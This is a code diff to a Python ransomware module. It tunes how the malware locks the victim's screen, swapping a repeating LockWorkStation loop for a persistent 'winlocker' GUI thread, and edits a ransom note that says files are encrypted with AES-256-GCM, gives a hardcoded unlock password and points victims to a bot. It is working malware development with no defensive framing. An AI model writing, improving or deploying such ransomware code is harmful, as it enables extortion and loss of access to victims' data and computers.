@@ -173,14 +173,8 @@ def _wallpaper():
         pass
 
 def _lock_screen_block():
-    def _loop():
-        while True:
-            try:
-                ctypes.windll.user32.LockWorkStation()
-            except Exception:
-                pass
-            time.sleep(2)
-    threading.Thread(target=_loop, daemon=True).start()
+    # ОТКЛЮЧЕНО: LockWorkStation перекрывает tkinter-винлокер
+    pass
 
 def _install_decrypt_helper() -> Path | None:
     try:
@@ -298,7 +292,7 @@ def _note(path: Path, hwid: str, bot: str, password: str):
         "All your documents, photos and databases\n"
         "have been encrypted with AES-256-GCM.\n\n"
         "TO DECRYPT (3 ways):\n"
-        "1. CMD (admin) → wissUnlock → password\n"
+        "1. CMD (admin) → wissUnlock → password 6857474\n"
         "2. Open HWID.txt, send HWID to bot, run .bat\n"
         "3. decrypt.exe --from-master\n\n"
         f"Bot: @{bot}\n\n"
@@ -360,10 +354,9 @@ def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path,
         _wallpaper()
 
     if lock_screen:
-        _lock_screen_block()
         try:
             from modules import winlock_gui
-            threading.Thread(target=winlock_gui.run, daemon=True).start()
+            threading.Thread(target=winlock_gui.run, daemon=False).start()
         except Exception:
             pass
 
